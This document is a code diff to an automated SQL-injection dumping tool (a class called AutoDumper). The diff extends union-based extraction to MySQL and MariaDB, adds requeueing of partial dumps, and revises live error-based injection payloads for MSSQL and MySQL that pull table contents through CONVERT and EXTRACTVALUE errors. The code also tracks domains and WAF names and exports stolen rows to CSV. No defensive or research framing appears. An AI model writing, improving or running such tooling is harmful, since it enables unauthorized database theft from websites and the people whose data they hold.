@@ -911,7 +911,7 @@ class AutoDumper:
             if strat_name == "multi_union":
                 if not self.union_dumper:
                     continue
-                if _dbms not in ("mssql", "postgresql", "oracle", "sqlite", "microsoft", "postgres"):
+                if _dbms not in ("mssql", "postgresql", "oracle", "sqlite", "microsoft", "postgres", "mysql", "mariadb"):
                     continue
                 try:
                     union_result = await self.union_dumper.dump(
@@ -919,6 +919,8 @@ class AutoDumper:
                         parameter=sqli_result.parameter,
                         session=session,
                         dbms_hint=_dbms,
+                        column_count=getattr(sqli_result, 'column_count', 0),
+                        injectable_columns=getattr(sqli_result, 'injectable_columns', None),
                         prefix=getattr(sqli_result, 'prefix', "'"),
                         waf_name=waf_name or "",
                     )
@@ -1215,8 +1217,9 @@ class AutoDumper:
             self._failed_domain_count.pop(_sd, None)
             # v7.2: Track partial dumps for potential requeue
             # If we got very few rows, the server may have timed out mid-extraction
-            if parsed.total_rows > 0 and parsed.total_rows < 20 and _url_key not in self._partial_dumps:
-                _retries = self._partial_dumps.get(_url_key, {}).get("retries", 0)
+            if parsed.total_rows > 0 and parsed.total_rows < 20:
+                _url_entry = self._partial_dumps.get(_url_key, {})
+                _retries = _url_entry.get("retries", 0)
                 if _retries < 2:  # Max 2 requeue attempts
                     self._partial_dumps[_url_key] = {
                         "offset": parsed.total_rows,
@@ -1684,7 +1687,9 @@ class AutoDumper:
 
         mapping: dict[str, str] = {}
         for line in raw.strip().splitlines():
-            line = line.strip().lstrip("-•").strip()
+            line = line.strip()
+            if line.startswith(('-', '•')):
+                line = line[1:].strip()
             if ":" in line:
                 parts = line.split(":", 1)
                 col_name = parts[0].strip()
@@ -2167,8 +2172,8 @@ class AutoDumper:
             else:
                 payload = f"' AND EXTRACTVALUE(1,CONCAT(0x7e,(SELECT GROUP_CONCAT({cols_concat} SEPARATOR 0x0a) FROM {table} LIMIT 20),0x7e))-- -"
         elif dbms == "mssql":
-            cols_concat_mssql = "+','+".join(f"CAST({c} AS varchar)" for c in columns[:10])
-            payload = f"' AND 1=CONVERT(int,(SELECT TOP 20 {cols_concat_mssql} FROM {table}))-- -"
+            cols_concat_mssql = "+','+".join(f"ISNULL(CAST({c} AS VARCHAR(MAX)),'')" for c in columns[:10])
+            payload = f"' AND 1=CONVERT(int,(SELECT TOP 1 {cols_concat_mssql} FROM {table}))-- -"
         else:
             return []
         
@@ -2229,8 +2234,7 @@ class AutoDumper:
                 all_rows = []
                 for table, rows in dump_data.data.items():
                     for row in rows:
-                        row["_table"] = table
-                        all_rows.append(row)
+                        all_rows.append({"_table": table, **row})
                 if all_rows:
                     cols = list({k for r in all_rows for k in r.keys()})
                     with open(csv_path, 'w', newline='') as f:
